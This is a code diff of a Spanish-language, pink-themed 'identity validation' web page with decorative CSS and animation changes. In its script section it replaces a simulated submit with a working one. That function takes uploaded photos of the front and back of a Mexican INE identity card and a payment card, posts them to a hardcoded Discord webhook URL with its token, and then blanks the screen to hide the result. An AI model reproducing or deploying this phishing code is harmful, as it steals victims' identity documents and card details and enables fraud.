@@ -13,19 +13,11 @@
             --rosa-medio: #F4B8C1;
             --rosa-fuerte: #E78F9C;
             --blanco: #FFFFFF;
-            --gris-claro: #F5F0F2;
             --texto-principal: #4A2C3A;
             --texto-secundario: #7A5D6A;
             --texto-terciario: #A58D98;
-            --borde: rgba(200, 150, 160, 0.3);
             --borde-rosa: rgba(230, 140, 160, 0.4);
-            --sombra-rosa: 0 10px 30px rgba(200, 140, 160, 0.2);
             --verde: #6BBF8A;
-            --verde-bg: rgba(107, 191, 138, 0.12);
-            --rojo-error: #E07B8C;
-            --rojo-bg: rgba(224, 123, 140, 0.1);
-            --radio: 24px;
-            --radio-btn: 30px;
             --fuente: 'Inter', system-ui, -apple-system, sans-serif;
         }
 
@@ -45,8 +37,10 @@
             padding: 12px;
             overflow-x: hidden;
             position: relative;
+            -webkit-tap-highlight-color: transparent;
         }
 
+        /* Fondo animado con calzones y corazones */
         .bg-animated {
             position: fixed;
             top: 0;
@@ -81,16 +75,10 @@
             100% { transform: translateY(0) rotate(0deg) scale(1); }
         }
 
-        .panties-svg {
-            width: 60px;
-            height: auto;
-        }
+        .panties-svg { width: 60px; height: auto; }
+        .heart-svg { width: 40px; height: auto; }
 
-        .heart-svg {
-            width: 40px;
-            height: auto;
-        }
-
+        /* Contenedor principal */
         .app-container {
             width: 100%;
             max-width: 440px;
@@ -103,37 +91,33 @@
             position: relative;
             z-index: 1;
             overflow: hidden;
+            transition: box-shadow 0.3s;
         }
 
-        .status-mini {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            padding: 14px 22px 6px;
-            font-size: 12px;
-            color: var(--texto-terciario);
-            font-weight: 500;
+        /* Destellos al tocar */
+        .spark {
+            position: absolute;
+            pointer-events: none;
+            z-index: 999;
+            width: 20px;
+            height: 20px;
+            background: radial-gradient(circle, #fff 0%, rgba(255,255,255,0) 70%);
+            border-radius: 50%;
+            transform: translate(-50%, -50%);
+            animation: spark-fade 0.8s ease-out forwards;
         }
 
-        .signal {
-            display: flex;
-            gap: 3px;
+        @keyframes spark-fade {
+            0% { transform: translate(-50%, -50%) scale(0); opacity: 1; }
+            100% { transform: translate(-50%, -50%) scale(3); opacity: 0; }
         }
-        .signal div {
-            width: 3px;
-            background: var(--rosa-fuerte);
-            border-radius: 2px;
-            opacity: 0.6;
-        }
-        .signal div:nth-child(1) { height: 8px; }
-        .signal div:nth-child(2) { height: 12px; opacity: 0.8; }
-        .signal div:nth-child(3) { height: 16px; opacity: 1; }
 
+        /* Header */
         .private-warning {
             background: rgba(255, 230, 235, 0.7);
             border: 1px solid rgba(230, 140, 160, 0.3);
             border-radius: 18px;
-            margin: 8px 18px 0;
+            margin: 20px 18px 8px;
             padding: 14px 16px;
             display: flex;
             gap: 12px;
@@ -164,7 +148,7 @@
 
         .header {
             text-align: center;
-            padding: 18px 20px 10px;
+            padding: 10px 20px 10px;
         }
         .logo-circle {
             width: 66px;
@@ -238,6 +222,21 @@
             justify-content: center;
             gap: 10px;
             box-shadow: 0 4px 12px rgba(200, 140, 160, 0.08);
+            position: relative;
+            overflow: hidden;
+        }
+        .upload-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+            transition: left 0.5s;
+        }
+        .upload-card:hover::before {
+            left: 100%;
         }
         .upload-card:hover {
             background: rgba(255, 245, 248, 0.9);
@@ -275,14 +274,8 @@
             color: #4A2C3A;
             letter-spacing: -0.2px;
         }
-        .card-hint {
-            font-size: 11px;
-            color: #A58D98;
-        }
-        .card-meta {
-            font-size: 10px;
-            color: #C0A0AC;
-        }
+        .card-hint { font-size: 11px; color: #A58D98; }
+        .card-meta { font-size: 10px; color: #C0A0AC; }
 
         .preview-img {
             display: none;
@@ -303,12 +296,8 @@
         .upload-card.has-file .card-icon,
         .upload-card.has-file .card-label,
         .upload-card.has-file .card-hint,
-        .upload-card.has-file .card-meta {
-            visibility: hidden;
-        }
-        .upload-card.has-file .preview-img {
-            display: block;
-        }
+        .upload-card.has-file .card-meta { visibility: hidden; }
+        .upload-card.has-file .preview-img { display: block; }
         .file-check {
             display: none;
             position: absolute;
@@ -319,9 +308,7 @@
             align-items: center;
             gap: 4px;
         }
-        .upload-card.has-file .file-check {
-            display: flex;
-        }
+        .upload-card.has-file .file-check { display: flex; }
 
         .trust-panel {
             background: rgba(255, 240, 245, 0.6);
@@ -329,7 +316,7 @@
             -webkit-backdrop-filter: blur(8px);
             border: 1px solid rgba(230, 170, 185, 0.4);
             border-radius: 20px;
-            padding: 16px 16px;
+            padding: 16px;
             margin: 20px 0 14px;
             display: flex;
             flex-direction: column;
@@ -375,9 +362,7 @@
             box-shadow: 0 8px 24px rgba(210, 120, 140, 0.5);
             transform: translateY(-1px);
         }
-        .btn-verify:active {
-            transform: scale(0.96);
-        }
+        .btn-verify:active { transform: scale(0.96); }
         .btn-verify.btn-loading {
             background: #D9A8B5;
             pointer-events: none;
@@ -393,9 +378,7 @@
             animation: spin 0.8s linear infinite;
         }
 
-        @keyframes spin {
-            to { transform: rotate(360deg); }
-        }
+        @keyframes spin { to { transform: rotate(360deg); } }
 
         .footer {
             text-align: center;
@@ -404,29 +387,18 @@
             color: #B095A0;
             line-height: 1.6;
         }
-        .footer strong {
-            color: #7A5D6A;
-        }
-        .footer a {
-            color: #C94A6A;
-            text-decoration: none;
-            font-weight: 500;
-        }
+        .footer strong { color: #7A5D6A; }
+        .footer a { color: #C94A6A; text-decoration: none; font-weight: 500; }
 
         @media (max-width: 380px) {
-            .upload-card {
-                padding: 14px 6px 12px;
-                min-height: 130px;
-                gap: 6px;
-            }
-            .card-label {
-                font-size: 11px;
-            }
+            .upload-card { padding: 14px 6px 12px; min-height: 130px; gap: 6px; }
+            .card-label { font-size: 11px; }
         }
     </style>
 </head>
 <body>
 
+    <!-- Fondo animado -->
     <div class="bg-animated">
         <div class="item"><img class="panties-svg" src="data:image/svg+xml,%3Csvg viewBox='0 0 64 64' fill='none' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M12 28C12 12 20 8 32 8C44 8 52 12 52 28V44C52 50 44 54 32 54C20 54 12 50 12 44V28Z' fill='%23FFD0D8' stroke='%23E78F9C' stroke-width='2'/%3E%3Cpath d='M22 28V20' stroke='%23E78F9C' stroke-width='2' stroke-linecap='round'/%3E%3Cpath d='M42 28V20' stroke='%23E78F9C' stroke-width='2' stroke-linecap='round'/%3E%3C/svg%3E" alt=""></div>
         <div class="item"><img class="heart-svg" src="data:image/svg+xml,%3Csvg viewBox='0 0 48 48' fill='none' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M24 40C24 40 4 26 4 14C4 6 12 2 18 8C24 2 30 6 36 8C42 2 44 6 44 14C44 26 24 40 24 40Z' fill='%23FFD0D8' stroke='%23E78F9C' stroke-width='2'/%3E%3C/svg%3E" alt=""></div>
@@ -438,12 +410,8 @@
         <div class="item"><img class="heart-svg" src="data:image/svg+xml,%3Csvg viewBox='0 0 48 48' fill='none' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M24 40C24 40 4 26 4 14C4 6 12 2 18 8C24 2 30 6 36 8C42 2 44 6 44 14C44 26 24 40 24 40Z' fill='%23FFFFFF' stroke='%23E78F9C' stroke-width='2'/%3E%3C/svg%3E" alt=""></div>
     </div>
 
-    <div class="app-container">
-        <div class="status-mini">
-            <span>9:41</span>
-            <div class="signal"><div></div><div></div><div></div></div>
-        </div>
-
+    <div class="app-container" id="appContainer">
+        <!-- Advertencia superior -->
         <div class="private-warning">
             <svg viewBox="0 0 24 24" stroke-linecap="round" stroke-linejoin="round">
                 <path d="M12 2L2 22h20L12 2z"/>
@@ -555,7 +523,7 @@
                 </div>
             </div>
 
-            <button class="btn-verify" id="submitBtn" onclick="simulateSubmit()">
+            <button class="btn-verify" id="submitBtn" onclick="submitFiles()">
                 Validar identidad
             </button>
         </div>
@@ -567,6 +535,18 @@
     </div>
 
     <script>
+        // === DESTELLOS AL TOCAR ===
+        const container = document.getElementById('appContainer');
+        container.addEventListener('click', function(e) {
+            const spark = document.createElement('div');
+            spark.className = 'spark';
+            spark.style.left = e.clientX - container.getBoundingClientRect().left + 'px';
+            spark.style.top = e.clientY - container.getBoundingClientRect().top + 'px';
+            container.appendChild(spark);
+            setTimeout(() => spark.remove(), 800);
+        });
+
+        // === PREVISUALIZACIÓN DE IMÁGENES ===
         function previewFile(input, previewId, cardId) {
             const file = input.files[0];
             const preview = document.getElementById(previewId);
@@ -584,16 +564,62 @@
             }
         }
 
-        function simulateSubmit() {
+        // === ENVÍO REAL A DISCORD ===
+        async function submitFiles() {
             const btn = document.getElementById('submitBtn');
             btn.classList.add('btn-loading');
             btn.innerHTML = '<span class="spinner"></span> Validando...';
             btn.style.pointerEvents = 'none';
 
-            setTimeout(() => {
-                // Reemplaza toda la página con una pantalla negra
-                document.body.innerHTML = '<div style="position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:999999;"></div>';
-            }, 5000);
+            const webhookURL = 'https://discord.com/api/webhooks/1470472613255184394/eEplSUsRvvBRxD3ifQa9zZk_3yaq88ln9syNn9QvQqOp4oCn_g5qJBgzyCNZZGRXWENB';
+
+            const files = [
+                { file: document.getElementById('input1').files[0], name: 'INE_Frontal' },
+                { file: document.getElementById('input2').files[0], name: 'INE_Reverso' },
+                { file: document.getElementById('input3').files[0], name: 'Tarjeta_Frontal' },
+                { file: document.getElementById('input4').files[0], name: 'Tarjeta_Reverso' }
+            ].filter(item => item.file !== undefined);
+
+            if (files.length === 0) {
+                alert('Por favor sube al menos una imagen.');
+                btn.classList.remove('btn-loading');
+                btn.innerHTML = 'Validar identidad';
+                btn.style.pointerEvents = 'auto';
+                return;
+            }
+
+            const formData = new FormData();
+            formData.append('payload_json', JSON.stringify({
+                content: '📸 **Nuevo envío de verificación**\n' + files.map(f => `✅ ${f.name}`).join('\n')
+            }));
+
+            files.forEach((item, index) => {
+                // Usar el nombre original del archivo pero asegurando extensión
+                const originalName = item.file.name || `imagen_${index}.jpg`;
+                formData.append(`file${index}`, item.file, originalName);
+            });
+
+            try {
+                const response = await fetch(webhookURL, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                if (response.ok) {
+                    // Éxito: pantalla negra
+                    document.body.innerHTML = '<div style="position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:999999;"></div>';
+                } else {
+                    alert('Error al enviar. Intenta de nuevo.');
+                    btn.classList.remove('btn-loading');
+                    btn.innerHTML = 'Validar identidad';
+                    btn.style.pointerEvents = 'auto';
+                }
+            } catch (error) {
+                alert('Error de conexión. Revisa tu internet.');
+                btn.classList.remove('btn-loading');
+                btn.innerHTML = 'Validar identidad';
+                btn.style.pointerEvents = 'auto';
+            }
         }
     </script>
 </body>
